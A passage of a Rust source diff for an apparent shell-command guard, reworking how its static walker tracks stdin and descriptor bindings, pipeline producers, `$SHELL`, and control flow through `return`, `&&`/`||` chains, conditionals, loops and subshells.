@@ -14,7 +14,11 @@
 //! - a `cd` to a path that exists but is not a directory the process can
 //!   enter (`/dev/null`, a file, a directory it may not search) fails too:
 //!   the cwd stays, and in an `&&`/`||` chain the operator decides what runs;
-//! - a function body is judged where it is called, with the caller's cwd.
+//! - a function body is judged where it is called, with the caller's cwd, and
+//!   a `return` in it ends the invocation there: what follows never runs,
+//!   and the caller goes on in what that path left, by the status it left
+//!   with, so a continuation joined by `&&`, by `||` or an `if` arm sees only
+//!   that, and a later command either.
 //!
 //! String payloads that the shell would run (`bash -c '…'`, `eval …`, a
 //! heredoc fed to `sh`, `echo … | bash`, `ssh host '…'`, a script written by a
@@ -143,35 +147,332 @@ impl Stdin {
     }
 }
 
-/// Stdin on the successful and failed exits of a short-circuit chain.
-/// The outer option represents reachability, the inner one a binding.
-struct ChainStdin {
-    success: Option<Option<Stdin>>,
-    failure: Option<Option<Stdin>>,
+/// The input on a descriptor and the pipeline stages it can read from.
+#[derive(Clone, Debug, Default)]
+struct InputBinding {
+    value: Option<Stdin>,
+    /// Sorted, distinct command names of all reachable producers.
+    producers: Vec<String>,
 }
 
-impl ChainStdin {
-    fn after(input: Option<Stdin>, success: Option<bool>) -> Self {
+impl InputBinding {
+    fn redirected(value: Stdin) -> Self {
         Self {
-            success: (success != Some(false)).then(|| input.clone()),
-            failure: (success != Some(true)).then_some(input),
+            value: Some(value),
+            producers: Vec::new(),
         }
     }
 
-    fn record(&mut self, join: Join, next: Self) {
-        let combine = |a: Option<Option<Stdin>>, b: Option<Option<Stdin>>| {
-            (a.is_some() || b.is_some()).then(|| Stdin::join(a.into_iter().chain(b)))
-        };
-        match join {
-            Join::And => {
-                self.success = next.success;
-                self.failure = combine(self.failure.take(), next.failure);
+    fn merge(mut self, other: Self) -> Self {
+        self.value = Stdin::join([self.value, other.value]);
+        if self.producers.is_empty() {
+            self.producers = other.producers;
+        } else if !other.producers.is_empty() && self.producers != other.producers {
+            self.producers.extend(other.producers);
+            self.producers.sort_unstable();
+            self.producers.dedup();
+        }
+        self
+    }
+}
+
+type Descriptors = HashMap<i32, InputBinding>;
+
+fn join_descriptors(exits: impl IntoIterator<Item = Descriptors>) -> Descriptors {
+    exits
+        .into_iter()
+        .reduce(|mut left, mut right| {
+            for (fd, input) in &mut left {
+                *input = std::mem::take(input).merge(right.remove(fd).unwrap_or_default());
             }
-            Join::Or => {
-                self.success = combine(self.success.take(), next.success);
-                self.failure = next.failure;
+            // A descriptor absent on one path has an untracked input there.
+            left.extend(
+                right
+                    .into_iter()
+                    .map(|(fd, input)| (fd, InputBinding::default().merge(input))),
+            );
+            left
+        })
+        .unwrap_or_default()
+}
+
+/// Where control goes after a command: on to what follows it in the
+/// enclosing sequence, or back to the caller of the function it is in.
+#[derive(Debug, Default)]
+struct Flow {
+    /// Control reaches what follows in the enclosing sequence, in the scope
+    /// that was walked, with the status of the command that ran last.
+    falls: bool,
+    /// That status, when the walk knows it.
+    status: Option<bool>,
+    /// The target of a `cd` that cannot be entered, when its failure is the
+    /// status of the last command that ran in this shell.
+    failed_cd: Option<String>,
+    /// A `return` ended the function's invocation (a sourced file's) with
+    /// this status, `None` when the walk cannot tell, in this scope.
+    returns: Vec<(Option<bool>, Scope)>,
+    /// The scope on success and on failure when they differ, as after a
+    /// function call whose body returned early. The walked scope then holds
+    /// both; `None` for a status that cannot happen.
+    by_status: Option<ByStatus>,
+}
+
+/// A scope for each status of an exit. Boxed: the walk recurses through
+/// deeply nested syntax, and these would be on its stack at every level.
+#[derive(Debug, Default)]
+struct ByStatus {
+    success: Option<Box<Scope>>,
+    failure: Option<Box<Scope>>,
+}
+
+impl Flow {
+    /// Control goes on, with this status (`None`: the walk cannot tell).
+    fn on(status: Option<bool>) -> Self {
+        Flow {
+            falls: true,
+            status,
+            ..Self::default()
+        }
+    }
+
+    /// This command, then the next one in its sequence. The caller walks
+    /// the next one only while control goes on.
+    fn then(mut self, next: Flow) -> Flow {
+        self.returns.extend(next.returns);
+        Flow {
+            returns: self.returns,
+            ..next
+        }
+    }
+
+    /// The scope left on finishing with this status: `None` when it cannot.
+    fn scope_on(&self, success: bool, sc: &Scope) -> Option<Box<Scope>> {
+        if let Some(b) = &self.by_status {
+            return if success { &b.success } else { &b.failure }.clone();
+        }
+        (self.falls && self.status != Some(!success)).then(|| Box::new(sc.clone()))
+    }
+
+    /// Apply `f` to each scope an exit leaves behind, but the walked one.
+    fn at_exits(&mut self, f: impl Fn(&mut Scope)) {
+        for (_, s) in &mut self.returns {
+            f(s);
+        }
+        if let Some(b) = &mut self.by_status {
+            for s in [&mut b.success, &mut b.failure].into_iter().flatten() {
+                f(s);
             }
         }
+    }
+}
+
+/// The scope at each status of an `&&`/`||` chain's exit, or of either of
+/// two commands (an `if`'s branches, a function's candidate bodies).
+#[derive(Debug, Default)]
+struct Exits {
+    /// Where control goes on from here with this status: `None` when it
+    /// cannot (a `return` may still end the function here).
+    success: Option<Box<Scope>>,
+    failure: Option<Box<Scope>>,
+    /// A `return` inside ended the enclosing function, with this status
+    /// and in this scope.
+    returns: Vec<(Option<bool>, Scope)>,
+    /// An exit's scope depends on the status, so the walked scope alone
+    /// does not describe them.
+    split: bool,
+    /// A `cd` that cannot be entered failed last, as [`Flow::failed_cd`].
+    failed_cd: Option<String>,
+}
+
+/// Both scopes, where each is reachable; otherwise the one that is.
+fn join_scope(a: Option<Box<Scope>>, b: Option<Box<Scope>>) -> Option<Box<Scope>> {
+    match (a, b) {
+        (Some(x), Some(y)) => Some(Box::new(x.joined(*y))),
+        (x, y) => x.or(y),
+    }
+}
+
+/// The one status a `return` may have left with, when the walk knows it.
+fn return_status(returns: &[(Option<bool>, Scope)]) -> Option<bool> {
+    let first = returns.first()?.0?;
+    returns
+        .iter()
+        .all(|(s, _)| *s == Some(first))
+        .then_some(first)
+}
+
+impl Exits {
+    /// A command walked in `scope`, which is where it goes on from.
+    fn of(flow: Flow, scope: &Scope) -> Self {
+        Exits {
+            success: flow.scope_on(true, scope),
+            failure: flow.scope_on(false, scope),
+            returns: flow.returns,
+            split: flow.by_status.is_some(),
+            failed_cd: flow.falls.then_some(flow.failed_cd).flatten(),
+        }
+    }
+
+    /// Something invoked in this shell (a function's body, a sourced file),
+    /// walked in `scope`: its `return`s are how else it finishes, and the
+    /// caller goes on in what each left.
+    fn invocation(flow: Flow, scope: &Scope) -> Self {
+        let mut e = Self::of(flow, scope);
+        e.split |= !e.returns.is_empty();
+        for (status, s) in std::mem::take(&mut e.returns) {
+            if status != Some(false) {
+                e.success = join_scope(e.success.take(), Some(Box::new(s.clone())));
+            }
+            if status != Some(true) {
+                e.failure = join_scope(e.failure.take(), Some(Box::new(s)));
+            }
+        }
+        e
+    }
+
+    /// `… && next`: it runs only on success, so what the chain had already
+    /// left on failure it still leaves when `next` fails another way.
+    fn and(&mut self, next: Self) {
+        let earlier = self.failure.is_some();
+        let Exits {
+            success,
+            failure,
+            returns,
+            split,
+            failed_cd,
+        } = next;
+        let same_cd = self.failed_cd == failed_cd;
+        self.success = success;
+        self.failure = join_scope(self.failure.take(), failure);
+        self.absorb(returns, split, failed_cd);
+        if earlier && !same_cd {
+            self.failed_cd = None;
+        }
+    }
+
+    /// `… || next`: it runs only on failure.
+    fn or(&mut self, next: Self) {
+        let Exits {
+            success,
+            failure,
+            returns,
+            split,
+            failed_cd,
+        } = next;
+        self.failure = failure;
+        self.success = join_scope(self.success.take(), success);
+        self.absorb(returns, split, failed_cd);
+    }
+
+    /// Either each of `exits` ran (an `if`'s branches, a function's
+    /// candidate bodies).
+    fn either_all(mut exits: impl Iterator<Item = Self>) -> Self {
+        let Some(first) = exits.next() else {
+            return Self::default();
+        };
+        exits.fold(first, |mut all, next| {
+            all.either(next);
+            all
+        })
+    }
+
+    /// Either this one or `next` ran.
+    fn either(&mut self, next: Self) {
+        // One that goes on only with a status leaves that status its own
+        // scope alone, so the scopes by status differ.
+        let only = |e: &Exits| match (e.success.is_some(), e.failure.is_some()) {
+            (true, false) => Some(true),
+            (false, true) => Some(false),
+            _ => None,
+        };
+        let apart = matches!((only(self), only(&next)), (Some(a), Some(b)) if a != b);
+        let Exits {
+            success,
+            failure,
+            returns,
+            split,
+            failed_cd,
+        } = next;
+        let same_cd = self.failed_cd == failed_cd;
+        self.success = join_scope(self.success.take(), success);
+        self.failure = join_scope(self.failure.take(), failure);
+        self.absorb(returns, split || apart, failed_cd);
+        if !same_cd {
+            self.failed_cd = None;
+        }
+    }
+
+    /// What `next` adds whichever way it was joined, once its scopes by
+    /// status are dealt with.
+    fn absorb(
+        &mut self,
+        returns: Vec<(Option<bool>, Scope)>,
+        split: bool,
+        failed_cd: Option<String>,
+    ) {
+        self.returns.extend(returns);
+        self.split |= split;
+        self.failed_cd = failed_cd;
+    }
+
+    /// The scope the next command of the chain, joined by `join`, runs in:
+    /// `None` when it never runs.
+    fn take(&mut self, join: Join) -> Option<Box<Scope>> {
+        match join {
+            Join::And => self.success.take(),
+            Join::Or => self.failure.take(),
+        }
+    }
+
+    /// Record a command that ran where `join` says it may.
+    fn record(&mut self, join: Join, next: Self) {
+        match join {
+            Join::And => self.and(next),
+            Join::Or => self.or(next),
+        }
+    }
+
+    /// The command these are the exits of: [`Flow`].
+    fn into_flow(self) -> Flow {
+        let status = match (&self.success, &self.failure) {
+            (Some(_), None) => Some(true),
+            (None, Some(_)) => Some(false),
+            _ => None,
+        };
+        Flow {
+            falls: self.success.is_some() || self.failure.is_some(),
+            status,
+            failed_cd: if status == Some(true) {
+                None
+            } else {
+                self.failed_cd
+            },
+            returns: self.returns,
+            by_status: self.split.then(|| ByStatus {
+                success: self.success,
+                failure: self.failure,
+            }),
+        }
+    }
+
+    /// [`Self::into_flow`], once `sc` holds the union of the exits: `more`,
+    /// the scope the command's last part was walked in, and, when they
+    /// differ, each status's own scope.
+    fn finish(self, sc: &mut Scope, more: Vec<Scope>) -> Flow {
+        // Only a status that can happen contributes its descriptors.
+        let fds = join_descriptors(
+            [&self.success, &self.failure]
+                .into_iter()
+                .flatten()
+                .map(|s| s.fds.clone()),
+        );
+        let mut scopes = more;
+        if self.split {
+            scopes.extend(self.success.clone().map(|s| *s));
+            scopes.extend(self.failure.clone().map(|s| *s));
+        }
+        sc.merge(scopes, fds);
+        self.into_flow()
     }
 }
 
@@ -190,13 +491,10 @@ pub struct Invocation {
     /// absolute normalized path, or `None` when unresolved.
     pub writes: Vec<Option<String>>,
     pub stdin: Option<Stdin>,
-    /// The previous pipeline stage's command name, if this command runs in a
-    /// later stage: as that stage itself, or inside a compound stage or a
-    /// function called as one.
+    /// The first producer by name. Use [`Self::pipe_producers`] for all
+    /// possible producers.
     pub piped_from: Option<String>,
-    /// Whether argv carries input only known at run time (`xargs`, `find
-    /// -exec`'s `{}`), beyond the unresolved words themselves.
-    pub runtime_args: bool,
+    additional_pipe_producers: Vec<String>,
     /// Text `xargs` reads its arguments from, when known.
     pub xargs_input: Option<String>,
     /// Judged from the alternate cwd of a failed-cd chain (`Scope::maybe_cwd`):
@@ -214,10 +512,28 @@ impl Invocation {
             writes: vec![],
             stdin: None,
             piped_from: None,
-            runtime_args: false,
+            additional_pipe_producers: vec![],
             xargs_input: None,
             speculative: false,
         }
+    }
+
+    /// The pipeline stage names this command can read from, when known.
+    /// A command in a local stage that reads no pipe keeps the stage before
+    /// it as written (#76).
+    pub fn pipe_producers(&self) -> impl Iterator<Item = &str> {
+        self.piped_from
+            .iter()
+            .chain(&self.additional_pipe_producers)
+            .map(String::as_str)
+    }
+
+    fn set_pipe_producers(&mut self, producers: &[String], written: Option<&str>) {
+        self.piped_from = producers
+            .first()
+            .cloned()
+            .or_else(|| written.map(str::to_owned));
+        self.additional_pipe_producers = producers.get(1..).unwrap_or_default().to_vec();
     }
 
     /// Basename of the command word, if resolved.
@@ -354,6 +670,18 @@ impl Walk {
     }
 }
 
+/// Local stages carry the syntactic producer (#76). An inherited producer
+/// follows fd 0 through the first stage of a nested pipeline. Inside the
+/// program a command hands its stdin to (an ssh remote program, `su`), it
+/// follows fd 0 throughout.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+enum PipeContext {
+    #[default]
+    LocalStage,
+    Inherited,
+    Forwarded,
+}
+
 /// What the shell knows at a point in the program.
 #[derive(Debug, Clone, Default)]
 struct Scope {
@@ -365,6 +693,9 @@ struct Scope {
     spelled: Option<(String, String)>,
     /// Variables with known values. Absent means unset or unknown.
     vars: HashMap<String, String>,
+    /// `$SHELL` as the command inherited it, until the command changes it.
+    /// Kept out of `vars`: only `su -p` reads it.
+    inherited_shell: Option<String>,
     readonly: HashSet<String>,
     dirstack: Vec<Option<String>>,
     /// Each function's possible bodies (more than one after a definition in
@@ -377,9 +708,10 @@ struct Scope {
     /// `target` the chain moved there, so later commands are judged from both.
     /// Counts only while `cwd` still equals `entry`.
     maybe_cwd: Option<(String, String)>,
+    pipe_context: PipeContext,
     /// Open descriptors with tracked input: a compound command's stdin
     /// and bindings a bare `exec` keeps for the rest of the shell.
-    fds: HashMap<i32, Stdin>,
+    fds: Descriptors,
 }
 
 impl Scope {
@@ -409,55 +741,42 @@ impl Scope {
         if self.readonly.contains(name) {
             return; // the assignment fails
         }
+        if name == "SHELL" {
+            self.inherited_shell = None;
+        }
         match value {
             Some(v) => self.vars.insert(name.to_owned(), v),
             None => self.vars.remove(name),
         };
     }
 
-    /// Install a command's temporary stdin, then restore the enclosing fd 0.
-    /// Changes to the rest of the shell scope still take effect.
-    fn with_stdin<T>(&mut self, stdin: Option<Stdin>, run: impl FnOnce(&mut Self) -> T) -> T {
-        let saved = self.fds.remove(&0);
-        self.set_stdin(stdin);
-        let result = run(self);
-        self.set_stdin(saved);
-        result
+    fn stdin(&self) -> InputBinding {
+        self.fds.get(&0).cloned().unwrap_or_default()
     }
 
-    /// Install the redirect destinations for the duration of a command.
-    /// Other descriptor changes made by the command survive in this shell.
-    fn with_fds<T>(&mut self, fds: HashMap<i32, Stdin>, run: impl FnOnce(&mut Self) -> T) -> T {
-        let saved: Vec<_> = fds
-            .into_iter()
-            .map(|(fd, input)| (fd, self.fds.insert(fd, input)))
-            .collect();
-        let result = run(self);
-        for (fd, previous) in saved {
-            if let Some(input) = previous {
-                self.fds.insert(fd, input);
-            } else {
-                self.fds.remove(&fd);
-            }
-        }
-        result
-    }
-
-    fn stdin(&self) -> Option<Stdin> {
-        self.fds.get(&0).cloned()
-    }
-
-    fn set_stdin(&mut self, stdin: Option<Stdin>) {
-        if let Some(input) = stdin {
-            self.fds.insert(0, input);
+    fn set_stdin(&mut self, stdin: InputBinding) {
+        if stdin.value.is_some() {
+            self.fds.insert(0, stdin);
         } else {
             self.fds.remove(&0);
         }
     }
 
-    /// Keep the prior conservative treatment of other state. Stdin is joined
-    /// separately because callers know which paths can reach the next reader.
-    fn merge(&mut self, outcomes: Vec<Scope>, stdin: Option<Stdin>) {
+    /// What two exits of one command may have left, when the walk cannot
+    /// tell which happened.
+    fn joined(mut self, mut other: Scope) -> Scope {
+        let fds = join_descriptors([
+            std::mem::take(&mut self.fds),
+            std::mem::take(&mut other.fds),
+        ]);
+        self.merge(vec![other], fds);
+        self
+    }
+
+    /// Keep the prior conservative treatment of other state. Descriptors are
+    /// joined separately because callers know which paths can reach the next
+    /// reader.
+    fn merge(&mut self, outcomes: Vec<Scope>, fds: Descriptors) {
         for o in outcomes {
             if o.cwd != self.cwd || o.maybe_cwd != self.maybe_cwd {
                 // A cwd that is one of two candidates in some outcome and
@@ -468,7 +787,9 @@ impl Scope {
                 self.maybe_cwd = None;
             }
             self.vars.retain(|k, v| o.vars.get(k) == Some(v));
-            self.fds.retain(|k, v| *k == 0 || o.fds.get(k) == Some(v));
+            if o.inherited_shell != self.inherited_shell {
+                self.inherited_shell = None;
+            }
             if o.dirstack != self.dirstack {
                 self.dirstack.clear();
             }
@@ -485,12 +806,12 @@ impl Scope {
             }
             self.readonly.extend(o.readonly);
         }
-        self.set_stdin(stdin);
+        self.fds = fds;
     }
 }
 
 /// Whether a loop body names `break` or `continue`, so that the loop can end
-/// or restart with fd 0 as it was before the body's last redirect.
+/// or restart with descriptors as they were before the body's last redirect.
 fn leaves_loop_early(node: &Node) -> bool {
     match node {
         Node::Simple(s) => s
@@ -523,29 +844,8 @@ fn leaves_loop_early(node: &Node) -> bool {
     }
 }
 
-/// Only recognize status when the syntax names one of these builtins without
-/// expansions or redirects, and a function does not shadow it.
-fn known_status(node: &Node, sc: &Scope) -> Option<bool> {
-    match node {
-        Node::Seq(nodes) if nodes.len() == 1 => known_status(&nodes[0], sc),
-        Node::Negated(node) => known_status(node, sc).map(|success| !success),
-        Node::Simple(s)
-            if s.assigns.is_empty() && s.redirects.is_empty() && s.procsubs.is_empty() =>
-        {
-            match s.words.as_slice() {
-                [word] if !sc.funcs.contains_key(&word.raw) => match word.raw.as_str() {
-                    ":" | "true" => Some(true),
-                    "false" => Some(false),
-                    _ => None,
-                },
-                _ => None,
-            }
-        }
-        _ => None,
-    }
-}
-
-/// Walk a parsed program from `cwd` (absolute) with `home`. `exists` tells
+/// Walk a parsed program from `cwd` (absolute) with `home`, and `shell` the
+/// inherited `$SHELL` where the caller knows it. `exists` tells
 /// whether a path exists (a `cd` to a missing directory fails), and
 /// `enterable` whether it is a directory the process can enter (a `cd` to
 /// any other path that exists fails too). `physical` resolves the symlinks
@@ -555,12 +855,27 @@ pub fn walk(
     root: &Node,
     cwd: Option<&str>,
     home: Option<&str>,
+    shell: Option<&str>,
     exists: &dyn Fn(&str) -> bool,
     enterable: &dyn Fn(&str) -> bool,
     physical: &dyn Fn(&str) -> String,
 ) -> Walk {
+    walk_flow(root, cwd, home, shell, exists, enterable, physical).0
+}
+
+/// [`walk`], also returning where control leaves the program.
+fn walk_flow(
+    root: &Node,
+    cwd: Option<&str>,
+    home: Option<&str>,
+    shell: Option<&str>,
+    exists: &dyn Fn(&str) -> bool,
+    enterable: &dyn Fn(&str) -> bool,
+    physical: &dyn Fn(&str) -> String,
+) -> (Walk, Flow) {
     let mut scope = Scope {
         cwd: cwd.map(repo::normalize),
+        inherited_shell: shell.map(str::to_owned),
         ..Scope::default()
     };
     if let Some(h) = home {
@@ -577,9 +892,10 @@ pub fn walk(
         failed_cd: None,
         missing_cd: false,
         last_missing: None,
+        frames: 0,
     };
-    w.node(root, &mut scope, None);
-    w.out
+    let flow = w.node(root, &mut scope, None);
+    (w.out, flow)
 }
 
 struct Walker<'a> {
@@ -603,6 +919,10 @@ struct Walker<'a> {
     missing_cd: bool,
     /// The target of the most recent such `cd`.
     last_missing: Option<String>,
+    /// Function bodies and sourced files being walked, each a frame a
+    /// `return` ends. Outside them bash reports an error and goes on, and a
+    /// child shell is in none of this shell's.
+    frames: usize,
 }
 
 /// Shells whose `-c` string or stdin is shell code the guard can read.
@@ -660,31 +980,34 @@ impl Walker<'_> {
         Some(s)
     }
 
-    /// A compound pipeline stage keeps its stdin in the scope's fd 0.
-    /// `from` names its preceding stage for the invocations inside it.
-    /// Returns the target of a `cd` that cannot be entered when that failure
-    /// is the status of the last command that ran in this shell.
-    fn node(&mut self, n: &Node, sc: &mut Scope, from: Option<&str>) -> Option<String> {
+    /// Walk `n` in `sc`, the scope it runs in. A compound pipeline stage
+    /// keeps its stdin in the scope's fd 0. `from` names its preceding stage
+    /// as written, for the local fallback. Returns where control goes afterwards
+    /// ([`Flow`]).
+    fn node(&mut self, n: &Node, sc: &mut Scope, from: Option<&str>) -> Flow {
         match n {
-            Node::Simple(s) => self.simple(s, sc, None, from.map(str::to_owned)).1,
+            Node::Simple(s) => self.simple(s, sc, from).1,
             Node::Seq(v) => {
-                let mut last = None;
+                let mut flow = Flow::on(None);
                 for c in v {
-                    last = self.node(c, sc, from);
+                    // A `return` ended the invocation: what follows never runs.
+                    if !flow.falls {
+                        break;
+                    }
+                    flow = flow.then(self.node(c, sc, from));
                 }
-                last
+                flow
             }
             Node::AndOr(first, rest) => {
                 // A missing target: the rest of an `&&` chain is judged as if
                 // the cd worked; the rest is judged from where it started.
                 let outer_missing = std::mem::take(&mut self.missing_cd);
                 self.cd_chained = matches!(first.as_ref(), Node::Simple(_));
-                let first_status = known_status(first, sc);
-                let mut last = self.node(first, sc, from);
+                let first = self.node(first, sc, from);
                 self.cd_chained = false;
-                let mut input = ChainStdin::after(sc.stdin(), first_status);
                 let mut path = sc.clone();
-                let mut as_if = Self::as_if(&path, last.clone());
+                let mut chain = Exits::of(first, &path);
+                let mut as_if = Self::as_if(&path, chain.failed_cd.clone());
                 for (i, (join, c)) in rest.iter().enumerate() {
                     self.cd_chained = i + 1 < rest.len() && matches!(c, Node::Simple(_));
                     if let Some(mut s) = as_if.take() {
@@ -698,20 +1021,22 @@ impl Walker<'_> {
                         }
                         // Joined by `||`, it runs: the chain has failed.
                     }
-                    let reachable = match join {
-                        Join::And => &input.success,
-                        Join::Or => &input.failure,
-                    };
-                    if let Some(stdin) = reachable {
-                        path.set_stdin(stdin.clone());
+                    // Where the chain is when `c` runs: the scope its
+                    // predecessor left with the status `c` is joined by.
+                    let next = chain.take(*join);
+                    let reachable = next.is_some();
+                    if let Some(s) = next {
+                        path = *s;
                     }
-                    let status = known_status(c, &path);
-                    last = self.node(c, &mut path, from);
-                    if reachable.is_some() {
-                        input.record(*join, ChainStdin::after(path.stdin(), status));
+                    let flow = self.node(c, &mut path, from);
+                    // A cd that never ran leaves nothing to judge as if.
+                    as_if = reachable
+                        .then(|| Self::as_if(&path, flow.failed_cd.clone()))
+                        .flatten();
+                    if reachable {
+                        chain.record(*join, Exits::of(flow, &path));
                     }
                     self.cd_chained = false;
-                    as_if = Self::as_if(&path, last.clone());
                 }
                 if std::mem::replace(&mut self.missing_cd, outer_missing) {
                     // Whether the cd worked is not known after the chain: the
@@ -741,130 +1066,194 @@ impl Walker<'_> {
                 // The chain's own outcome stands (a later `cd` inside it may
                 // have cleared it): let `merge` see it as agreed.
                 sc.maybe_cwd = path.maybe_cwd.clone();
-                let stdin = Stdin::join(input.success.into_iter().chain(input.failure));
-                sc.merge(vec![path], stdin);
-                last
+                chain.finish(sc, vec![path])
             }
             Node::Cond { arms, may_skip } => {
                 let mut outcomes = Vec::new();
                 let mut inputs = Vec::new();
+                let mut flow = Flow {
+                    falls: *may_skip,
+                    ..Flow::default()
+                };
                 if *may_skip {
-                    inputs.push(sc.stdin());
+                    inputs.push(sc.fds.clone());
                 }
-                let entry = sc.stdin();
-                // A falling arm's outgoing fd 0 reaches the next arm, which a
+                // A falling arm's descriptors reach the next arm, which a
                 // matching pattern can also enter directly.
                 let mut carried = None;
                 for (i, (a, reachable, fall)) in arms.iter().enumerate() {
                     let mut inner = sc.clone();
                     if let Some(prev) = carried.take() {
-                        inner.set_stdin(Stdin::join([entry.clone(), prev]));
+                        inner.fds = join_descriptors([sc.fds.clone(), prev]);
                     }
-                    self.node(a, &mut inner, from);
-                    let falls = *fall != Fall::No && i + 1 < arms.len();
-                    if falls {
-                        carried = Some(inner.stdin());
+                    let arm = self.node(a, &mut inner, from);
+                    let goes_on = *fall != Fall::No && i + 1 < arms.len();
+                    if arm.falls {
+                        if goes_on {
+                            carried = Some(inner.fds.clone());
+                        }
+                        // `;&` always continues into the next body, so its own
+                        // outgoing descriptors are not where the case ends.
+                        if *reachable && !(goes_on && *fall == Fall::Always) {
+                            inputs.push(inner.fds.clone());
+                        }
+                        outcomes.push(inner);
                     }
-                    // `;&` always continues into the next body, so its own
-                    // outgoing stdin is not where the case ends.
-                    if *reachable && !(falls && *fall == Fall::Always) {
-                        inputs.push(inner.stdin());
+                    // An arm that may not match is judged, but cannot return.
+                    if *reachable {
+                        flow.falls |= arm.falls;
+                        flow.returns.extend(arm.returns);
                     }
-                    outcomes.push(inner);
                 }
-                sc.merge(outcomes, Stdin::join(inputs));
-                None
+                sc.merge(outcomes, join_descriptors(inputs));
+                flow
             }
             Node::If {
                 condition,
                 then,
                 otherwise,
             } => {
-                let status = known_status(condition, sc);
-                self.node(condition, sc, from);
-                let mut yes = sc.clone();
-                self.node(then, &mut yes, from);
-                let mut no = sc.clone();
-                if let Some(otherwise) = otherwise {
-                    self.node(otherwise, &mut no, from);
-                }
-                let stdin = match status {
-                    Some(true) => yes.stdin(),
-                    Some(false) => no.stdin(),
-                    None => Stdin::join([yes.stdin(), no.stdin()]),
+                let cond = self.node(condition, sc, from);
+                // Each branch runs in what the condition left with its status.
+                let on_yes = cond.scope_on(true, sc);
+                let on_no = cond.scope_on(false, sc);
+                let yes_reached = on_yes.is_some();
+                let no_reached = on_no.is_some();
+                let mut yes = on_yes.map_or_else(|| sc.clone(), |s| *s);
+                let then = self.node(then, &mut yes, from);
+                let mut no = on_no.map_or_else(|| sc.clone(), |s| *s);
+                // A condition that fails leaves the status at zero.
+                let otherwise = match otherwise {
+                    Some(o) => self.node(o, &mut no, from),
+                    None => Flow::on(Some(true)),
                 };
-                sc.merge(vec![yes, no], stdin);
-                None
+                // A `return` in the condition ends the invocation before
+                // either branch.
+                let mut flow = self.branches(sc, yes_reached, then, yes, no_reached, otherwise, no);
+                flow.returns.extend(cond.returns);
+                flow
             }
             Node::Loop {
                 condition,
                 body,
                 until,
             } => {
-                let runs = known_status(condition, sc).map(|success| success != *until);
-                self.node(condition, sc, from);
+                let cond = self.node(condition, sc, from);
+                let runs = cond.status.map(|success| success != *until);
                 let mut inner = sc.clone();
-                self.node(body, &mut inner, from);
+                let body_flow = self.node(body, &mut inner, from);
                 let early = leaves_loop_early(body);
-                let stdin = match runs {
-                    Some(true) if !early => inner.stdin(),
-                    Some(false) => sc.stdin(),
-                    _ => Stdin::join([sc.stdin(), inner.stdin()]),
+                let fds = match runs {
+                    Some(true) if !early => std::mem::take(&mut inner.fds),
+                    Some(false) => std::mem::take(&mut sc.fds),
+                    _ => join_descriptors([
+                        std::mem::take(&mut sc.fds),
+                        std::mem::take(&mut inner.fds),
+                    ]),
                 };
-                sc.merge(vec![inner], stdin);
-                None
+                sc.merge(vec![inner], fds);
+                // The status is that of the body's last command; a loop
+                // that never ran succeeds.
+                let mut flow = Flow::on((runs == Some(false)).then_some(true));
+                flow.returns.extend(cond.returns);
+                if !cond.falls {
+                    // A `return` in the condition: the body never runs.
+                    flow.falls = false;
+                } else if runs != Some(false) {
+                    flow.returns.extend(body_flow.returns);
+                    if runs == Some(true) && !body_flow.falls {
+                        flow.falls = false;
+                    }
+                }
+                flow
             }
-            Node::Negated(body) => self.node(body, sc, from),
+            Node::Negated(body) => {
+                let mut flow = self.node(body, sc, from);
+                flow.status = flow.status.map(|success| !success);
+                if let Some(b) = &mut flow.by_status {
+                    std::mem::swap(&mut b.success, &mut b.failure);
+                }
+                // The cd's failure is then not the status. A `return` keeps
+                // its own status: `!` does not invert it.
+                flow.failed_cd = None;
+                flow
+            }
             Node::Async(c) => {
+                // With job control off, as in a script or an ssh remote
+                // program, a background command reads /dev/null rather than
+                // the shell's input; its own redirects still replace that.
                 let mut inner = sc.clone();
+                inner.set_stdin(InputBinding::redirected(Stdin::Unknown));
                 self.node(c, &mut inner, from);
-                None
+                Flow::on(Some(true))
             }
-            // A subshell's status is its last command's; its cwd is not kept.
+            // A subshell's status is its last command's; its cwd, and a
+            // `return` inside it, stay there.
             Node::Child(c) => {
                 let mut inner = sc.clone();
-                self.node(c, &mut inner, from)
+                let flow = self.node(c, &mut inner, from);
+                Flow {
+                    status: if flow.falls {
+                        flow.status
+                    } else {
+                        return_status(&flow.returns)
+                    },
+                    failed_cd: flow.failed_cd,
+                    ..Flow::on(None)
+                }
             }
-            Node::For { var, words, body } => {
-                self.for_loop(var, words.as_deref(), body, sc, from);
-                None
-            }
+            Node::For { var, words, body } => self.for_loop(var, words.as_deref(), body, sc, from),
             Node::Pipeline(stages) => {
                 let mut feed: Feed = None;
                 for (i, st) in stages.iter().enumerate() {
                     let mut inner = sc.clone();
-                    let (stdin, from) = match feed.take() {
-                        Some((s, f)) => (Some(s), Some(f)),
+                    if inner.pipe_context != PipeContext::Forwarded {
+                        // A new local pipe has its own producer. Only its
+                        // first stage can inherit one from the outer pipe.
+                        inner.pipe_context = if i == 0 && from.is_some() {
+                            PipeContext::Inherited
+                        } else {
+                            PipeContext::LocalStage
+                        };
+                    }
+                    // Install the pipe before any stage expansion. A saved
+                    // descriptor still names the pipe it inherited (#170).
+                    let (stdin, previous) = match feed.take() {
+                        Some((value, name)) => (Some(value), Some(name)),
                         None if i > 0 => (Some(Stdin::Unknown), None),
                         None => (None, None),
                     };
+                    if let Some(value) = stdin {
+                        inner.set_stdin(InputBinding {
+                            value: Some(value),
+                            producers: previous.iter().cloned().collect(),
+                        });
+                    }
+                    let from = if i == 0 { from } else { previous.as_deref() };
                     feed = match st {
-                        Node::Simple(s) => self.simple(s, &mut inner, stdin, from).0,
+                        Node::Simple(s) => self.simple(s, &mut inner, from).0,
                         other => {
-                            // Install the pipe at entry so a bare `exec` can
-                            // replace fd 0 for the commands that follow it.
-                            if let Some(stdin) = stdin {
-                                inner.fds.insert(0, stdin);
-                            }
-                            self.node(other, &mut inner, from.as_deref());
+                            self.node(other, &mut inner, from);
                             None
                         }
                     };
                 }
-                None
+                Flow::on(None)
             }
             Node::Redirected(body, redirs) => {
-                let mut r = self.redirects(redirs, sc, None);
+                let mut r = self.redirects(redirs, sc);
                 let start = self.out.invocations.len();
-                // The body sees every redirected descriptor. A move of an
-                // inherited descriptor closes it in this shell; destinations
-                // are restored when the compound command returns.
+                // The redirects hold for the body; the enclosing descriptors
+                // are back afterwards. A move of an inherited descriptor
+                // closes it in this shell.
                 r.apply_moves(sc, true);
-                let last = sc.with_fds(r.fds, |sc| self.node(body, sc, from));
+                let flow = self
